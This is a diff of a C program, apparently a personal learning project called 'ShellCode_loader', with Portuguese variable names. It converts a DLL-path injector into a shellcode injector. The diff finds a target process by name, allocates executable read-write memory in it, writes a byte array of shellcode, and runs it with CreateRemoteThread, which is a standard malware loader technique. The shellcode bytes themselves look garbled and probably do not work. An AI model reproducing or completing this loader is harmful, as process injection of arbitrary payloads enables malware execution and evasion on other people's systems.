@@ -8,15 +8,15 @@
 
 
 int main(void){
-    DWORD permissao = PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ;
+    DWORD permissao = PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ | PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION;
     DWORD flags = TH32CS_SNAPPROCESS;
     DWORD init_pid = 0;
     PROCESSENTRY32W struct_process;
     char caminho[] = "C:\\Users\\KingF\\OneDrive\\Área de Trabalho\\aff, meo2\\ShellCode_loader\\Struct_PE.c";
     char shellcode[] = "\x48\x65\x00\x65\x00\x48\x48\x48\x4c\x41\x4a\x31\xb1\x8b\x4a\x8b\x4a\x48\x8b\x4c\x81\x75\x66\x75\x80\x75\xeb\x48\xeb\x8b\x4c\x0f\x8b\x48\x4c\x8b\x4c\x4d\x48\x68\x68\x48\x48\x48\x41";
     DWORD Tipo_aloc = MEM_COMMIT;
-    DWORD Protecao = PAGE_READWRITE;
-    LPCVOID ptr_char = &caminho;
+    DWORD Protecao = PAGE_EXECUTE_READWRITE;
+    LPCVOID ptr_char = shellcode;
     SIZE_T Tanto_mem = 64;
 
     void *init_proc;
@@ -47,13 +47,15 @@ int main(void){
 
                     printf("este e o PID atual --  %lu -- nome: %ls \n", init_pid, struct_process.szExeFile);
 
-                    if (struct_process.szExeFile == "WinExec.exe"){
+                    if (wcscmp(struct_process.szExeFile, L"WinExec.exe") == 0){
                         printf("Opa \n");
+                        break;
                     }
 
                 }else{
-                    printf("Este e o ultimo PID %lu -- nome: %ls \n", init_pid, struct_process);
+                    printf("Este e o ultimo PID %lu -- nome: %ls \n", init_pid, struct_process.szExeFile);
                     break;
+                    
                     
                 }
             }
@@ -65,21 +67,21 @@ int main(void){
             }else{
                 printf("abertura feita \n");
 
-                LPVOID Aloca_mem = VirtualAllocEx(Abr_proc,NULL, sizeof(caminho), Tipo_aloc, Protecao);
+                LPVOID Aloca_mem = VirtualAllocEx(Abr_proc,NULL, sizeof(shellcode), Tipo_aloc, Protecao);
 
                 if (Aloca_mem == NULL){
                     printf("Aconteceu um erro %lu \n", GetLastError());
                 }else{
                     printf("Tduo certo \n");
 
-                    BOOL Escreve_proc = WriteProcessMemory(Abr_proc, Aloca_mem, ptr_char, Tanto_mem, NULL);
+                    BOOL Escreve_proc = WriteProcessMemory(Abr_proc, Aloca_mem, ptr_char, sizeof(shellcode), NULL);
 
                     if (Escreve_proc == 0){
                         printf("Houve um erro na hora %lu \n", GetLastError());
                     }else{
                         printf("certo \n");
 
-                        HANDLE Thread_remota = CreateRemoteThread(Abr_proc, NULL, 0, (LPTHREAD_START_ROUTINE)LoadLibraryA, Aloca_mem, 0, NULL);
+                        HANDLE Thread_remota = CreateRemoteThread(Abr_proc, NULL, 0, (LPTHREAD_START_ROUTINE)Aloca_mem, NULL, 0, NULL);
 
                         if (Thread_remota == NULL){
                             printf("Houve um erro %lu \n", GetLastError());
